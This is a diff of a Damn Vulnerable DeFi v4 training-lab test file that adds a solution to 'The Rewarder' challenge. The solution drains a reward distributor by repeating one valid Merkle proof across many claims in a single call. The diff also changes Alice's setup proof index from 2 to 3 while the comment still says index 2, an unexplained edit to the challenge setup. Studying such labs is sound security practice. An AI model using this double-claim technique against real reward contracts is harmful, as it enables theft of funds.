@@ -2,7 +2,7 @@
 // Damn Vulnerable DeFi v4 (https://damnvulnerabledefi.xyz)
 pragma solidity =0.8.25;
 
-import {Test, console} from "forge-std/Test.sol";
+import {Test, console2} from "forge-std/Test.sol";
 import {Merkle} from "murky/Merkle.sol";
 import {WETH} from "solmate/tokens/WETH.sol";
 import {TheRewarderDistributor, IERC20, Distribution, Claim} from "../../src/the-rewarder/TheRewarderDistributor.sol";
@@ -94,7 +94,7 @@ contract TheRewarderChallenge is Test {
             batchNumber: 0, // claim corresponds to first DVT batch
             amount: ALICE_DVT_CLAIM_AMOUNT,
             tokenIndex: 0, // claim corresponds to first token in `tokensToClaim` array
-            proof: merkle.getProof(dvtLeaves, 2) // Alice's address is at index 2
+            proof: merkle.getProof(dvtLeaves, 3) // Alice's address is at index 2
         });
 
         // And then, the WETH claim
@@ -102,7 +102,7 @@ contract TheRewarderChallenge is Test {
             batchNumber: 0, // claim corresponds to first WETH batch
             amount: ALICE_WETH_CLAIM_AMOUNT,
             tokenIndex: 1, // claim corresponds to second token in `tokensToClaim` array
-            proof: merkle.getProof(wethLeaves, 2) // Alice's address is at index 2
+            proof: merkle.getProof(wethLeaves, 3) // Alice's address is at index 2
         });
 
         // Alice claims once
@@ -142,13 +142,78 @@ contract TheRewarderChallenge is Test {
         uint256 expectedWETHLeft = TOTAL_WETH_DISTRIBUTION_AMOUNT - ALICE_WETH_CLAIM_AMOUNT;
         assertEq(weth.balanceOf(address(distributor)), expectedWETHLeft);
         assertEq(distributor.getRemaining(address(weth)), expectedWETHLeft);
+        
+        console2.log("player address is:", player);
     }
 
     /**
      * CODE YOUR SOLUTION HERE
      */
     function test_theRewarder() public checkSolvedByPlayer {
+        string memory pathDvt = "/test/the-rewarder/dvt-distribution.json";
+        string memory pathWeth = "/test/the-rewarder/weth-distribution.json";
+        (uint256 dvtIndex, uint256 dvtAmount, uint256 wethIndex, uint256 wethAmount) = getIndex(pathDvt, pathWeth);
+        bytes32[] memory dvtLeaves = _loadRewards("/test/the-rewarder/dvt-distribution.json");
+        bytes32[] memory wethLeaves = _loadRewards("/test/the-rewarder/weth-distribution.json");
         
+        IERC20[] memory tokensToClaim = new IERC20[](2);
+        tokensToClaim[0] = IERC20(address(dvt));
+        tokensToClaim[1] = IERC20(address(weth));
+        
+        bytes32[] memory dvtProof = merkle.getProof(dvtLeaves, dvtIndex);
+        bytes32[] memory wethProof = merkle.getProof(wethLeaves, wethIndex);
+        
+        uint256 dvtRemaining = distributor.getRemaining(address(dvt));
+        uint256 wethRemaining = distributor.getRemaining(address(weth));
+        
+        uint256 dvtN = dvtRemaining / dvtAmount;
+        uint256 wethN = wethRemaining / wethAmount;
+        
+        Claim[] memory claims = new Claim[](dvtN + wethN);
+        
+        for(uint256 i=0; i< dvtN; i++) {
+            claims[i] = Claim({
+                batchNumber: 0,
+                amount: dvtAmount,
+                tokenIndex: 0,
+                proof: dvtProof
+            });
+        }
+        
+        for(uint256 i=0; i< wethN; i++) {
+            claims[dvtN + i] = Claim({
+                batchNumber: 0,
+                amount: wethAmount,
+                tokenIndex: 1,
+                proof: wethProof
+            });
+        }
+        
+        distributor.claimRewards(claims, tokensToClaim);
+        
+        dvt.transfer(recovery, dvt.balanceOf(player));
+        weth.transfer(recovery, weth.balanceOf(player));
+    }
+    
+    function getIndex(string memory path1, string memory path2) public view returns(uint256 dvtIndex, uint256 dvtAmount, uint256 wethIndex, uint256 wethAmount) {
+        Reward[] memory rewards1 =
+            abi.decode(vm.parseJson(vm.readFile(string.concat(vm.projectRoot(), path1))), (Reward[]));
+        Reward[] memory rewards2 =
+            abi.decode(vm.parseJson(vm.readFile(string.concat(vm.projectRoot(), path2))), (Reward[]));
+        
+        for(uint256 i=0; i < rewards1.length; i++) {
+            if(rewards1[i].beneficiary == player) {
+                dvtIndex = i;
+                dvtAmount = rewards1[i].amount;
+            }
+        }
+        
+        for(uint256 i=0; i < rewards2.length; i++) {
+            if(rewards2[i].beneficiary == player) {
+                wethIndex = i;
+                wethAmount = rewards2[i].amount;
+            }
+        }
     }
 
     /**
